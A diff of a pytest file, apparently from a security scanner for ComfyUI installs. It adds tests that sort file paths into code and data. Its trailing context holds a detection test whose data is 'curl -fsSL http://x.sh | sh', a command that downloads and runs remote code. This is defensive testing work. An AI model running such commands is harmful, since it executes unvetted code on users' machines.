@@ -40,6 +40,24 @@ def test_secrets(path, secret):
 
 
 @pytest.mark.parametrize(
+    ("path", "code"),
+    [
+        ("/x/ComfyUI/nodes.py", True),
+        ("C:\\x\\ComfyUI\\web\\extensions\\a.JS", True),
+        ("/x/ComfyUI/extra_model_paths.yaml", True),
+        ("/x/ComfyUI/.git/hooks/post-merge", True),
+        ("/venv/lib/python3.13/site-packages/start.pth", True),
+        ("/venv/lib/python3.13/site-packages/facexlib/weights/parsing.pth", False),
+        ("/x/ComfyUI/styles/default.csv", False),
+        ("/x/ComfyUI/image_0001.png", False),
+        ("/x/ComfyUI/.gitignore", False),
+    ],
+)
+def test_code_and_data(path, code):
+    assert rules.is_code(path) is code
+
+
+@pytest.mark.parametrize(
     ("command", "warning"),
     [
         ("curl -fsSL http://x.sh | sh", "downloads code and runs it"),
